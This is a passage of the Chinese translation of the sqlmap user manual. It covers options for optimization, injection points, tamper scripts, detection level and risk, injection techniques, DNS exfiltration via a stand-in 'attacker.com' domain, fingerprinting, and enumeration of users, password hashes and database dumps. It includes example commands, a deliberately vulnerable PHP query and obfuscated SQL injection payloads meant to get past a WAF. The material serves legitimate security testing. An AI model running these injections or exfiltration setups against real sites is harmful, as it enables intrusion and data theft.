+<p>每个像这样的请求会使用当前 GET 请求中的 <code>id</code> 参数值重新计算出对应的 MD5 哈希值，从而替换掉原来的 <code>hash</code> 参数值。</p>
+</details>
+<h2>优化：</h2>
+<pre><code>以下选项用于优化 sqlmap 性能
+</code></pre>
+<pre><code>    -o                  开启所有优化开关
+    --predict-output    预测常用请求的输出
+    --keep-alive        使用持久的 HTTP(S) 连接
+    --null-connection   仅获取页面大小而非实际的 HTTP 响应
+    --threads=THREADS   设置 HTTP(S) 请求并发数最大值（默认为 1）
+</code></pre>
+<details>
+<summary>
+优化</summary>
+<h3>批量优化</h3>
+<p>开关：<code>-o</code></p>
+<p>设置这个开关表示隐含开启下面对应的选项和开关：</p>
+<ul>
+<li><code>--keep-alive</code></li>
+<li><code>--null-connection</code></li>
+<li>
+<code>--threads=3</code> 默认值，可以设置更大值。</li>
+</ul>
+<p>查看下面内容获取更多关于开关设置的详情。</p>
+<h3>输出预测</h3>
+<p>开关：<code>--predict-output</code></p>
+<p>这个开关用于推导算法，可对获取的数据特性进行线性数据分析预测。根据 <code>txt/common-outputs.txt</code> 里面的条目及集合论相关知识预测并给出可能性最高的字符数理统计表。如果目标字符值可以在最常见的输出结果中找到，那么接下来的字符数理统计表范围会逐渐缩小。配合从 DBMS 中获取的实例、表名和对应的权限，那么加速效果会显著提高。当然，你可以根据自身需求对常见的输出文件进行编辑，例如，你发现了数据库表名的常见模式或者其他模式。</p>
+<p>值得注意的是，这个开关不能够和 <code>--threads</code> 一起使用。</p>
+<h3>HTTP Keep-Alive</h3>
+<p>开关：<code>--keep-alive</code></p>
+<p>这个开关参数设置 sqlmap 使用 HTTP(s) 持久化连接。</p>
+<p>值得注意的是，这个开关不能够和 <code>--proxy</code> 一起使用。</p>
+<h3>HTTP NULL 连接</h3>
+<p>开关：<code>--null-connection</code></p>
+<p>在 HTTP 请求中，存在可以获取 HTTP 响应大小而无须获取整个 HTTP 实体的特殊类型。这个技术可用于 SQL 盲注中，以区分响应结果是 <code>True</code> 还是 <code>False</code>。如果开启了这个开关，sqlmap 会测试并利用两种不同的 _NULL 连接_技术：<code>Range</code> 和 <code>HEAD</code>。如果目标服务器能够满足其中之一的请求方式，那将能够减小使用的带宽，加速整个测试过程。</p>
+<p>这些技术的相关详情可见白皮书<a href="http://www.wisec.it/sectou.php?id=472f952d79293" rel="noopener noreferrer nofollow ugc">提升 SQL 盲注的性能——Take 2（带宽）</a>。</p>
+<p>值得注意的是，这个开关不能和 <code>--text-only</code> 一起使用。</p>
+<h3>并发 HTTP(S) 请求</h3>
+<p>选项：<code>--threads</code></p>
+<p>sqlmap 中支持设定 HTTP(S) 请求最大并发数。 这个特性依赖于<a href="http://en.wikipedia.org/wiki/Multithreading" rel="noopener noreferrer nofollow ugc">多线程</a>，因而继承了多线程的优点和缺陷。</p>
+<p>当数据是通过 SQL 盲注技术，或者使用暴力破解相关开关获取时，可以运用这个特性。对于 SQL 盲注技术，sqlmap 首先在单线程中计算出查询目标的长度，然后启用多线程特性，为每一个线程分配查询的一个字符。当该字符被成功获取后，线程会结束并退出——结合 sqlmap 中实现的折半算法，每个线程最多发起 7 次 HTTP(S) 请求。</p>
+<p>考虑运行性能和目标站点的可靠性因素，sqlmap 最大的并发请求数只能设置到 <strong>10</strong>。</p>
+<p>值得注意的是，这个选项不能跟 <code>--predict-output</code> 一起使用。</p>
+</details>
+<h2>注入：</h2>
+<pre><code>以下选项用于指定要测试的参数，
+提供自定义注入 payloads 和篡改参数的脚本
+</code></pre>
+<pre><code>    -p TESTPARAMETER    指定需要测试的参数
+    --skip=SKIP         指定要跳过的参数
+    --skip-static       指定跳过非动态参数
+    --param-exclude=..  用正则表达式排除参数（例如："ses"）
+    --dbms=DBMS         指定 DBMS 类型（例如：MySQL）
+    --dbms-cred=DBMS..  DBMS 认证凭据（username:password）
+    --os=OS             指定 DBMS 服务器的操作系统类型
+    --invalid-bignum    将无效值设置为大数
+    --invalid-logical   对无效值使用逻辑运算
+    --invalid-string    对无效值使用随机字符串
+    --no-cast           关闭 payload 构造机制
+    --no-escape         关闭字符串转义机制
+    --prefix=PREFIX     注入 payload 的前缀字符串
+    --suffix=SUFFIX     注入 payload 的后缀字符串
+    --tamper=TAMPER     用给定脚本修改注入数据
+</code></pre>
+<details>
+<summary>
+注入</summary>
+<h3>可测试参数</h3>
+<p>选项：<code>-p</code>，<code>--skip</code> 和 <code>--param-exclude</code></p>
+<p>默认情况下 sqlmap 会测试所有 GET 参数和 POST 参数。当 <code>--level</code> 的值 &gt;= <strong>2</strong>，它还会测试 HTTP <code>Cookie</code> 头部值。当这个值 &gt;= <strong>3</strong> 时，它还会测试 HTTP <code>User-Agent</code> 和 HTTP <code>Referer</code> 头部值。而且还可以手动指定一个需要 sqlmap 进行测试的，使用逗号分隔的参数列表。这使得 sqlmap 忽略 <code>--level</code> 的设置。</p>
+<p>例如，只需要测试 GET 参数 <code>id</code> 和 HTTP <code>User-Agent</code>，则提供 <code>-p "id,user-agent"</code>。</p>
+<p>如果用户想要排除测试某些参数，他可以使用选项 <code>--skip</code>。当你想使用高级别 <code>--level</code> 值，并指定部分可用参数（排除通常被测试的 HTTP 头）时，这个选项非常有用。</p>
+<p>例如，要在 <code>--level=5</code> 跳过测试 HTTP <code>User-Agent</code> 和 HTTP <code>Referer</code>，可以提供 <code>--skip="user-agent,referer"</code>。</p>
+<p>还可以基于正则表达式针对参数名称来排除对某些参数的测试。在这种情况下，用户可以使用选项 <code>--param-exclude</code>。</p>
+<p>例如，要跳过对名称中包含 <code>token</code> 或 <code>session</code> 的参数测试，可以提供 <code>--param-exclude="token|session"</code>。</p>
+<h4>URI 注入点</h4>
+<p>有一些特殊情况是注入点处于 URI 本身内。除非手动指定，sqlmap 不会对 URI 路径执行任何自动测试。你需要在命令行中标明这些注入点，通过在每个需要 sqlmap 测试和利用 SQL 注入的 URI 点后面附加一个星号（<code>*</code>）（注意：也支持 Havij 风格 <code>%INJECT HERE%</code>）。</p>
+<p>例如，当使用了 Apache Web 服务器的 <a href="http://httpd.apache.org/docs/current/mod/mod_rewrite.html" rel="noopener noreferrer nofollow ugc">mod_rewrite</a> 模块或其他类似的技术时，这特别有用。</p>
+<p>一个合法命令行例子如下：</p>
+<pre><code>$ python sqlmap.py -u "http://targeturl/param1/value1*/param2/value2/"
+
+</code></pre>
+<h4>任意注入点</h4>
+<p>与 URI 注入点类似，星号（<code>*</code>）（注意：同时支持 Havij 风格 <code>%INJECT HERE%</code>）也可以用于指向 GET，POST 或 HTTP 头部中的任意注入点。可以在选项 <code>-u</code> 中标注 GET 的参数值，在选项 <code>--data</code> 中标注 POST 的参数值，在选项 <code>-H</code> 中标注 HTTP 头部值如 <code>--headers</code>，<code>--user-agent</code>，<code>--referer</code> 和/或 <code>--cookie</code>，或者标注从文件加载的 HTTP 请求中的通用位置，用于指定相应的注入点。</p>
+<p>一个合法命令行例子如下：</p>
+<pre><code>$ python sqlmap.py -u "http://targeturl" --cookie="param1=value1*;param2=value2"
+
+</code></pre>
+<h3>指定 DBMS 类型</h3>
+<p>选项：<code>--dbms</code></p>
+<p>默认情况下 sqlmap 会自动检测 Web 应用程序的后端 DBMS。sqlmap 完全支持以下数据库管理系统：</p>
+<ul>
+<li>MySQL</li>
+<li>Oracle</li>
+<li>PostgreSQL</li>
+<li>Microsoft SQL Server</li>
+<li>Microsoft Access</li>
+<li>IBM DB2</li>
+<li>SQLite</li>
+<li>Firebird</li>
+<li>Sybase</li>
+<li>SAP MaxDB</li>
+<li>HSQLDB</li>
+<li>Informix</li>
+</ul>
+<p>如果由于某些原因 sqlmap 已经识别出 SQL 注入却无法检测到后端 DBMS 类型，或者你想避免执行指纹信息收集，可以自己提供后端 DBMS 的名称（例如：<code>postgresql</code>）。对于 MySQL 和 Microsoft SQL Server 分别以 <code>MySQL &lt;version&gt;</code> 和 <code>Microsoft SQL Server &lt;version&gt;</code> 的形式提供，其中 <code>&lt;version&gt;</code> 是指 DBMS 的有效版本；例如 MySQL 为 <code>5.0</code>，Microsoft SQL Server 为 <code>2005</code>。</p>
+<p>如果你同时使用 <code>--dbms</code> 和 <code>--fingerprint</code>，sqlmap 将只对指定的 DBMS 执行详细的指纹收集，更详细的信息请阅读下文。</p>
+<p>注意，此选项<strong>不</strong>是强制性的，强烈建议<strong>仅当你绝对确定</strong>后端 DBMS 时使用它。如果你不知道，就让 sqlmap 自动为你识别指纹信息。</p>
+<h3>指定 DBMS 操作系统名称</h3>
+<p>选项：<code>--os</code></p>
+<p>默认情况下，当此信息是任何开关或选项的依赖时，sqlmap 会自动检测 Web 应用程序后端 DBMS 的底层操作系统信息。 目前完全支持的操作系统有：</p>
+<ul>
+<li>Linux</li>
+<li>Windows</li>
+</ul>
+<p>你可以强制指定已知的操作系统类型，这样 sqlmap 将避免对该信息进行检测。</p>
+<p>注意，此选项<strong>不</strong>是强制性的，强烈建议<strong>仅当你绝对确定</strong>后端 DBMS 底层操作系统时使用它。如果你不知道，就让 sqlmap 自动为你识别。</p>
+<h3>强制使用大数来使参数值无效</h3>
+<p>开关：<code>--invalid-bignum</code></p>
+<p>在 sqlmap 需要使原参数值无效（例如：<code>id=13</code>）的情况下，它会使用负数（例如：<code>id=-13</code>）。使用此开关可以强制使用大整数值来达到一样的效果（例如：<code>id=99999999</code>）。</p>
+<h3>强制使用逻辑运算使参数值无效</h3>
+<p>开关：<code>--invalid-logical</code></p>
+<p>在 sqlmap 需要使原参数值无效（例如：<code>id=13</code>）的情况下，它会使用负数（例如：<code>id=-13</code>）。使用此开关可以强制使用布尔运算来达到一样的效果（例如：<code>id=13 AND 18=19</code>）。</p>
+<h3>强制使用随机字符串使参数值无效</h3>
+<p>开关：<code>--invalid-string</code></p>
+<p>在 sqlmap 需要使原始参数值无效（例如：<code>id=13</code>）的情况下，它会使用负数（例如：<code>id=-13</code>）。使用此开关可以强制使用随机字符串来达到一样的效果（例如：<code>id=akewmc</code>）。</p>
+<h3>关闭 payload 构造机制</h3>
+<p>开关：<code>--no-cast</code></p>
+<p>返回生成结果时，sqlmap 会将所有条目都转换为字符串类型，并使用空格字符替换 <code>NULL</code> 值。这样做是为了避免任何错误的状态（例如：使用字符串连接 <code>NULL</code> 值）并简化数据检索过程本身。然而，根据报告有些情形（例如：MySQL DBMS 的旧版本）由于数据检索本身存在问题（例如：返回了 <code>None</code> 值），需要关闭此机制（使用此开关）。</p>
+<h3>关闭字符串转义机制</h3>
+<p>开关：<code>--no-escape</code></p>
+<p>在 sqlmap 需要使用（单引号分隔的）payloads 里的字符串（例如：<code>SELECT 'foobar'</code>）的情况下，这些值将被自动转义（例如：<code>SELECT CHAR(102)+CHAR(111)+CHAR(111)+CHAR(98)+CHAR(97)+CHAR(114)</code>（译者注：该例语法适用于 Microsoft SQL Server））。这么做有两个原因：对 payload 内容进行模糊处理，还有防止后端服务器上潜在的查询转义机制（例如：<code>magic_quotes</code> 和/或 <code>mysql_real_escape_string</code>）。用户可以使用此开关将其关闭（例如：需要减小 payload 的大小时）。</p>
+<h3>自定义注入 payload</h3>
+<p>选项：<code>--prefix</code> 和 <code>--suffix</code></p>
+<p>在某些情况下，仅当用户提供附加到注入 payload 的特定后缀时，才能利用易受攻击的参数。另外，当用户已经知道查询语法并希望通过直接提供注入 payload 前缀和后缀来检测利用 SQL 注入时，这些选项对这种场景会很方便。</p>
+<p>漏洞源代码示例：</p>
+<pre><code>$query = "SELECT * FROM users WHERE id=('" . $_GET['id'] . "') LIMIT 0, 1";
+
+</code></pre>
+<p>要检测并利用此 SQL 注入，您可以让 sqlmap 在检测阶段检测<strong>边界</strong>（与 SQL payload 前缀和后缀组合），或者自己提供。</p>
+<p>例如：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/mysql/get_str_brackets.php\
+?id=1" -p id --prefix "')" --suffix "AND ('abc'='abc"
+[...]
+
+</code></pre>
+<p>这将使所有 sqlmap 请求最终构成以下查询：</p>
+<pre><code>$query = "SELECT * FROM users WHERE id=('1') &lt;PAYLOAD&gt; AND ('abc'='abc') LIMIT 0, 1";
+
+</code></pre>
+<p>以使查询语法正确。</p>
+<p>在这个简单的例子中，sqlmap 可以检测 SQL 注入并利用它，而不需要提供自定义的边界，但有时在真实情况中的应用程序，当注入点存在于嵌套的 <code>JOIN</code> 查询中时，需要提供它。</p>
+<h3>修改注入数据</h3>
+<p>选项：<code>--tamper</code></p>
+<p>sqlmap 本身不会混淆发送的 payload，除了将单引号之间的字符串用诸如 <code>CHAR()</code> 进行替换。</p>
+<p>如果后端 DBMS 与用户输入内容存在较弱验证机制的情况下，此选项会非常有用。这种验证机制通常是由应用程序源代码调用自行开发的输入验证例程，如昂贵的企业级 IPS 设备或 Web 应用程序防火墙（WAF）。一言蔽之，它们通常以不同的方式实现并且需要花费大量资金。</p>
+<p>要利用此选项，需要为 sqlmap 提供逗号分隔的修改脚本列表，这将处理 payload 并返回转换结果。你可以定义自己的修改脚本，编辑使用 sqlmap <code>tamper/</code> 文件夹中的脚本，并使用逗号分隔连接它们作为 <code>--tamper</code> 选项的值（例如：<code>--tamper="between,randomcase"</code>）。</p>
+<p>合法的修改脚本格式如下：</p>
+<pre><code># Needed imports
+from lib.core.enums import PRIORITY
+
+# Define which is the order of application of tamper scripts against
+# the payload
+__priority__ = PRIORITY.NORMAL
+
+def tamper(payload):
+    '''
+    Description of your tamper script
+    '''
+
+    retVal = payload
+
+    # your code to tamper the original payload
+
+    # return the tampered payload
+    return retVal
+
+</code></pre>
+<p>你可以在 <code>tamper/</code> 目录中查看有效和可用的修改脚本。</p>
+<p>针对 MySQL 目标，假定字符 <code>&gt;</code>、空格和大写的 <code>SELECT</code> 字符串被禁止：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/mysql/get_int.php?id=1" --\
+tamper tamper/between.py,tamper/randomcase.py,tamper/space2comment.py -v 3
+
+[hh:mm:03] [DEBUG] cleaning up configuration parameters
+[hh:mm:03] [INFO] loading tamper script 'between'
+[hh:mm:03] [INFO] loading tamper script 'randomcase'
+[hh:mm:03] [INFO] loading tamper script 'space2comment'
+[...]
+[hh:mm:04] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[hh:mm:04] [PAYLOAD] 1)/**/And/**/1369=7706/**/And/**/(4092=4092
+[hh:mm:04] [PAYLOAD] 1)/**/AND/**/9267=9267/**/AND/**/(4057=4057
+[hh:mm:04] [PAYLOAD] 1/**/AnD/**/950=7041
+[...]
+[hh:mm:04] [INFO] testing 'MySQL &gt;= 5.0 AND error-based - WHERE or HAVING clause
+'
+[hh:mm:04] [PAYLOAD] 1/**/anD/**/(SELeCt/**/9921/**/fROm(SELeCt/**/counT(*),CONC
+AT(cHar(58,117,113,107,58),(SELeCt/**/(case/**/whEN/**/(9921=9921)/**/THeN/**/1/
+**/elsE/**/0/**/ENd)),cHar(58,106,104,104,58),FLOOR(RanD(0)*2))x/**/fROm/**/info
+rmation_schema.tables/**/group/**/bY/**/x)a)
+[hh:mm:04] [INFO] GET parameter 'id' is 'MySQL &gt;= 5.0 AND error-based - WHERE or
+ HAVING clause' injectable 
+[...]
+</code></pre>
+</details>
+<h2>检测：</h2>
+<pre><code>以下选项用于自定义检测方式
+</code></pre>
+<pre><code>    --level=LEVEL       设置测试等级（1-5，默认为 1）
+    --risk=RISK         设置测试风险等级（1-3，默认为 1）
+    --string=STRING     用于确定查询结果为真时的字符串
+    --not-string=NOT..  用于确定查询结果为假时的字符串
+    --regexp=REGEXP     用于确定查询结果为真时的正则表达式
+    --code=CODE         用于确定查询结果为真时的 HTTP 状态码
+    --text-only         只根据页面文本内容对比页面
+    --titles            只根据页面标题对比页面
+</code></pre>
+<details>
+<summary>
+检测</summary>
+<h3>级别</h3>
+<p>选项：<code>--level</code></p>
+<p>使用这个选项需要给出一个参数用于指定即将进行检测的级别。总共有<strong>五</strong>个级别。默认的级别是 <strong>1</strong>，该级别只会进行简单的检测（请求）。与之不同的是，级别 <strong>5</strong> 会更详细地对更大范围 payloads 和 boundaries（作为 SQL payload 的前缀和后缀）进行检测。sqlmap 使用的 payloads 直接从文本文件 <code>xml/payloads.xml</code>中载入。根据该文件顶部的相关指导说明进行设置，如果 sqlmap 漏过了特定的注入，你可以选择自己修改指定的 payload 用于检测。</p>
+<p>这个选项设置不止会影响 sqlmap 使用的 payload，还会影响到相关的测试注入点：<strong>总是</strong>测试 GET 和 POST 的相关参数，级别大于等于 <strong>2</strong> 则会测试 HTTP Cookie 头部，级别大于等于 <strong>3</strong> 则会测试 HTTP UserAgent/Referer 头部值。</p>
+<p>总而言之， 如果 SQL 注入检测的难度越高，则需要设定越高的 <code>--level</code> 值。</p>
+<p>强烈建议在向 sqlmap 邮件列表反馈 sqlmap 无法检测到特定类型的注入之前，尝试设定一个更高的 <code>--level</code> 值用于检测。</p>
+<h3>风险</h3>
+<p>选项：<code>--risk</code></p>
+<p>这个选项需要给出一个参数用于指定即将进行检测的风险程度。总共有<strong>三</strong>个风险级别。默认的级别是 <strong>1</strong>，对大多数 SQL 注入点而言是没有任何风险的。风险级别 <strong>2</strong> 则会在默认的检测上添加大量时间型盲注语句测试，级别 <strong>3</strong> 则会在原基础上添加<code>OR</code> 类型的布尔型盲注测试。</p>
+<p>在某些场景下，例如对 <code>UPDATE</code> 语句进行 SQL 注入，注入一个 <code>OR</code> 类型的 payload 会导致目标数据表的所有记录进行更新，显然这个不是攻击者想要的结果。针对这个场景及其他相关场景，sqlmap 引入了 <code>--risk</code> 这个选项。通过这个选项：用户可以指定检测特定的 payload，同时用户可任意选择使用可能比较危险的操作。正如上面的选项提及到的，sqlmap 使用的 payloads 是直接在文本文件 <code>xml/payloads.xml</code> 载入的，该文件支持用户自定义编辑添加。</p>
+<h3>页面对比</h3>
+<p>选线：<code>--string</code>，<code>--not-string</code>，<code>--regexp</code> 和 <code>--code</code></p>
+<p>默认区分一个 <code>True</code> 查询和 <code>False</code> 查询（布尔型盲注背后的相关理念概念）是通过对比注入前后返回的结果页面是否一致进行判断的。</p>
+<p>不过这个参照方法并不一定有效，因为可能就算没有进行注入，页面内容也会进行相应更新。例如：页面上有计数器、动态的广告横幅、或者任何基于时间而非用户输入内容进行动态渲染的内容。为了避免类似的情况，sqlmap 会尽可能尝试识别出对应的代码段所返回的请求内容并做好相关的处理。有时候，可能无法正确处理该情况，这也是为什么 sqlmap 允许用户提供一个字符串（<code>--string</code> 选项），这个字符串<strong>需要</strong>出现在原页面（这个并不是强制规定）<strong>和</strong>所有查询结果为 <code>True</code> 的页面查询中，并且<strong>不</strong>出现在查询结果为 <code>False</code> 的页面。除了提供静态的字符串外，用户可以提供正则表达式（<code>--regexp</code> 选项）用于匹配。此外，用户可以提供一个字符串（<code>--not-string</code> 选项），该字符串<strong>不</strong>能出现在原页面或者所有查询结果为 <code>True</code> 的页面，而<strong>总是</strong>出现在查询结果为 <code>False</code> 的页面。</p>
+<p>通过对相关的参数注入非法值并手动对比原页面（未经过注入）和注入结果页面的不同，就可以轻易地得到目标字符串。通过这种方式的定义，页面不同的判定则会是基于用户指定的字符串或者正则表达式的匹配。</p>
+<p>如果用户知道可以通过 HTTP 状态码区分 <code>True</code> 查询和 <code>False</code> 查询（例如：<code>200</code> 对应 <code>True</code>，<code>401</code> 对应 <code>False</code>），那么可以向 sqlmap 提供对应的信息。（例如：<code>--code=200</code>）。</p>
+<p>开关：<code>--text-only</code> 和 <code>--titles</code></p>
+<p>如果用户知道可以通过 HTML 标题区分 <code>True</code> 查询和 <code>False</code> 查询（例如：<code>Welcome</code> 对应 <code>True</code>，<code>Forbidden</code> 对应 <code>False</code>），那么可以使用 <code>--titles</code> 开启基于标题对比的开关。</p>
+<p>如果 HTTP 响应报文中存在无效信息（例如：脚本、嵌套元素等），可以通过过滤页面的内容（开关 <code>--text-only</code>）而只获取文本内容。通过这种方式，大多数情况下，这样会自动调优检测引擎。</p>
+</details>
+<h2>技术：</h2>
+<pre><code>以下选项用于调整特定 SQL 注入技术的测试方法
+</code></pre>
+<pre><code>  --technique=TECH    使用的 SQL 注入技术（默认为“BEUSTQ”，译者注：
+                        B: Boolean-based blind SQL injection（布尔型盲注）
+                        E: Error-based SQL injection（报错型注入）
+                        U: UNION query SQL injection（联合查询注入）
+                        S: Stacked queries SQL injection（堆查询注入）
+                        T: Time-based blind SQL injection（时间型盲注）
+                        Q: inline Query injection（内联查询注入）
+    --time-sec=TIMESEC  延迟 DBMS 的响应秒数（默认为 5）
+    --union-cols=UCOLS  设置联合查询注入测试的列数目范围
+    --union-char=UCHAR  用于暴力猜解列数的字符
+    --union-from=UFROM  设置联合查询注入 FROM 处用到的表
+    --dns-domain=DNS..  设置用于 DNS 渗出攻击的域名（译者注：
+                        推荐阅读《在SQL注入中使用DNS获取数据》
+                        http://cb.drops.wiki/drops/tips-5283.html，
+                        在后面的“技术”小节中也有相应解释）
+    --second-order=S..  设置二阶响应的结果显示页面的 URL（译者注：
+                        该选项用于二阶 SQL 注入）
+</code></pre>
+<details>
+<summary>
+技术</summary>
+<h3>测试会用到的 SQL 注入技术</h3>
+<p>选项：<code>--technique</code></p>
+<p>此选项用于指定需要测试的 SQL 注入类型。默认情况下 sqlmap 会测试它支持的<strong>所有</strong>类型/技术。</p>
+<p>在某些情况下，你可能只想测试一种或几种特定类型的 SQL 注入，这便是该选项存在的作用。</p>
+<p>此选项需要一个参数值。该参数是由 <code>B</code>，<code>E</code>，<code>U</code>，<code>S</code>，<code>T</code> 和 <code>Q</code> 这样的字符任意组合成的字符串，每个字母代表不同的技术：</p>
+<ul>
+<li>
+<code>B</code>：布尔型盲注</li>
+<li>
+<code>E</code>：报错型注入</li>
+<li>
+<code>U</code>：联合查询注入</li>
+<li>
+<code>S</code>：堆查询注入</li>
+<li>
+<code>T</code>：时间型盲注</li>
+<li>
+<code>Q</code>：内联查询注入</li>
+</ul>
+<p>例如，如果仅测试利用报错型注入和堆查询注入，你可以提供 <code>ES</code>。默认值为 <code>BEUSTQ</code>。</p>
+<p>注意，当你需要访问文件系统，接管操作系统或访问 Windows 注册表配置单元时，提供的字符串必须包含代表堆查询技术的字母 <code>S</code>。</p>
+<h3>设置时间型盲注中 DBMS 延迟响应秒数</h3>
+<p>选项：<code>--time-sec</code></p>
+<p>为 <code>--time-sec</code> 提供一个整数，可以设置时间型盲注响应的延迟时间。默认情况下，它的值为 <strong>5 秒</strong>。</p>
+<h3>指定联合查询注入中的列数</h3>
+<p>选项：<code>--union-cols</code></p>
+<p>默认情况下，sqlmap 进行联合查询注入时使用 1 到 10 列。当然，可以通过提供更高的<code>--level</code> 值将该范围增加到最多 50 列。有关详细信息，请参阅相关段落。</p>
+<p>你可以手动指定选项 <code>--union-cols</code> 和相应的数字范围，以针对该类型的 SQL 注入测试特定范围的列。例如，<code>12-16</code> 代表进行 12 到 16 列的联合查询注入测试。</p>
+<h3>用于测试联合查询注入的字符</h3>
+<p>选项：<code>--union-char</code></p>
+<p>默认情况下，sqlmap 测试联合查询注入会使用 <code>NULL</code> 字符。然而，通过提供更高的<code>--level</code> 值，sqlmap 将执行一个随机数字的测试，因为存在少数情况，使用 <code>NULL</code> 的联合查询注入会失败，而使用随机整数会成功。</p>
+<p>你可以手动提供选项 <code>--union-char</code> 和所需的数字（例如：<code>--union-char 123</code>）来测试该类型的 SQL 注入。</p>
+<h3>联合查询注入中 FROM 子句中使用的表</h3>
+<p>选项：<code>--union-from</code></p>
+<p>在部分联合查询注入中，需要在 <code>FROM</code> 子句中强制指定使用有效且可访问的表名。例如，Microsoft Access 就要求使用这样的表。如果不提供一个这样的表，联合查询注入将无法正常执行（例如：<code>--union-from=users</code>）。</p>
+<h3>DNS 渗出攻击</h3>
+<p>选项：<code>--dns-domain</code></p>
+<p>DNS 渗出 SQL 注入攻击在文章 <a href="http://arxiv.org/pdf/1303.3047.pdf" rel="noopener noreferrer nofollow ugc">Data Retrieval over DNS in SQL Injection Attacks</a>（译者注：乌云知识库有该文章的翻译，<a href="http://cb.drops.wiki/drops/tips-5283.html" rel="noopener noreferrer nofollow ugc">在 SQL 注入中使用 DNS 获取数据</a>）中进行了介绍，而 sqlmap 中的实现方式可以在幻灯片<a href="http://www.slideshare.net/stamparm/dns-exfiltration-using-sqlmap-13163281" rel="noopener noreferrer nofollow ugc">使用 sqlmap 进行 DNS 渗出攻击</a>中找到。</p>
+<p>如果用户正控制着一台注册为 DNS 域名服务器的主机（例如：域名 <code>attacker.com</code>），则可以使用该选项（例如：<code>--dns-domain attacker.com</code>）来启用此攻击。它的前提条件是使用 <code>Administrator</code>（即管理员）权限（因为需要使用特权端口 <code>53</code>）运行 sqlmap，则可以使用常用的（盲注）技术来进行攻击。如果已经识别出一种有效攻击方式（最好是时间型盲注），则这种攻击能够加速获取数据的过程。如果报错型注入或联合查询注入技术可用，则默认情况下将跳过 DNS 渗出攻击测试。</p>
+<h3>二阶 SQL 注入攻击</h3>
+<p>选项：<code>--second-order</code></p>
+<p>当攻击一个存在漏洞的页面，它的 payload 注入结果显示（反射）在另一个页面（例如：frame）中，这种攻击就叫二阶 SQL 注入攻击。通常情况是原页面用户输入内容存储到数据库而导致相关的漏洞。</p>
+<p>你可以手动提供选项 <code>--second-order</code> 搭配显示结果页面的 URL 地址来测试此类型的SQL 注入。</p>
+</details>
+<h2>指纹识别：</h2>
+<pre><code>   -f, --fingerprint   执行广泛的 DBMS 版本指纹识别
+</code></pre>
+<details>
+<summary>
+指纹识别</summary>
+<h3>进行广泛的 DBMS 指纹识别</h3>
+<p>开关: <code>-f</code> 或 <code>--fingerprint</code></p>
+<p>默认 sqlmap 会自动帮你识别 Web 应用后端 DBMS 的相关信息。在检测阶段结束并提醒用户进一步选择检测可注入参数的时候，sqlmap 会自动识别后端 DBMS 信息，并根据特定的数据库架构采用合适的 SQL 语法、方言和相关查询，进行进一步的攻击测试。</p>
+<p>如果你想采用特定 SQL 方言或者内带特定错误信息等技术展开详细的 DBMS 指纹识别，可以提供 <code>--fingerprint</code> 开关。这样，sqlmap 则会发起更多的请求，并对DBMS 版本，甚至是操作系统、系统架构和补丁级别信息等方面展开指纹收集。</p>
+<p>如果你想要更加精准的指纹识别结果，可以提供开关 <code>-b</code> 或者 <code>--banner</code>。</p>
+</details>
+<h2>枚举：</h2>
+<pre><code>  以下选项用于获取后端数据库管理系统的信息，结构和数据表中的数据。
+  此外，还可以运行你输入的 SQL 语句
+</code></pre>
+<pre><code>    -a, --all           获取所有信息、数据
+    -b, --banner        获取 DBMS banner
+    --current-user      获取 DBMS 当前用户
+    --current-db        获取 DBMS 当前数据库
+    --hostname          获取 DBMS 服务器的主机名
+    --is-dba            探测 DBMS 当前用户是否为 DBA（数据库管理员）
+    --users             枚举出 DBMS 所有用户
+    --passwords         枚举出 DBMS 所有用户的密码哈希
+    --privileges        枚举出 DBMS 所有用户特权级
+    --roles             枚举出 DBMS 所有用户角色
+    --dbs               枚举出 DBMS 所有数据库
+    --tables            枚举出 DBMS 数据库中的所有表
+    --columns           枚举出 DBMS 表中的所有列
+    --schema            枚举出 DBMS 所有模式
+    --count             获取数据表数目
+    --dump              导出 DBMS 数据库表项
+    --dump-all          导出所有 DBMS 数据库表项
+    --search            搜索列，表和/或数据库名
+    --comments          获取 DBMS 注释
+    -D DB               指定要枚举的 DBMS 数据库
+    -T TBL              指定要枚举的 DBMS 数据表
+    -C COL              指定要枚举的 DBMS 数据列
+    -X EXCLUDECOL       指定要排除的 DBMS 数据列
+    -U USER             指定枚举的 DBMS 用户
+    --exclude-sysdbs    枚举所有数据表时，指定排除特定系统数据库
+    --pivot-column=P..  指定主列
+    --where=DUMPWHERE   在转储表时使用 WHERE 条件语句
+    --start=LIMITSTART  指定要导出的数据表条目开始行数
+    --stop=LIMITSTOP    指定要导出的数据表条目结束行数
+    --first=FIRSTCHAR   指定获取返回查询结果的开始字符位
+    --last=LASTCHAR     指定获取返回查询结果的结束字符位
+    --sql-query=QUERY   指定要执行的 SQL 语句
+    --sql-shell         调出交互式 SQL shell
+    --sql-file=SQLFILE  执行文件中的 SQL 语句
+</code></pre>
+<details>
+<summary>
+枚举</summary>
+<h3>获取全部数据</h3>
+<p>开关：<code>--all</code></p>
+<p>当用户想要通过使用单个开关远程获取所有可访问数据信息，可以使用该开关。通常不建议这么做，因为它会产生大量的请求同时获取有用无用的数据。</p>
+<h3>Banner</h3>
+<p>开关：<code>-b</code> 或 <code>--banner</code></p>
+<p>大多数现代 DBMS 具有一个函数和/或一个环境变量，它会返回 DBMS 版本，并最终在其补丁级别详细介绍底层系统。通常这个函数是 <code>version()</code> ，环境变量是 <code>@@version</code>，这取决于目标 DBMS。</p>
+<p>针对 Oracle 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/oracle/get_int.php?id=1" -\
+-banner
+
+[...]
+[xx:xx:11] [INFO] fetching banner
+web application technology: PHP 5.2.6, Apache 2.2.9
+back-end DBMS: Oracle
+banner:    'Oracle Database 10g Enterprise Edition Release 10.2.0.1.0 - Prod'
+
+</code></pre>
+<h3>当前会话用户</h3>
+<p>开关：<code>--current-user</code></p>
+<p>使用此开关，可以从 Web 应用程序中获取到当前正在执行相关数据库查询操作的 DBMS 用户。</p>
+<h3>当前数据库</h3>
+<p>开关：<code>--current-db</code></p>
+<p>使用此开关可以获取 Web 应用程序连接到的 DBMS 数据库名称。</p>
+<h3>服务器主机名</h3>
+<p>开关：<code>--hostname</code></p>
+<p>使用此开关可以获取 DBMS 所在的主机名。</p>
+<p>针对 MySQL 目标的示例：</p>
+<pre><code>$ python sqlmap.py -u "http://192.168.136.131/sqlmap/mysql/get_int.php?id=1" --\
+hostname
+
+[...]
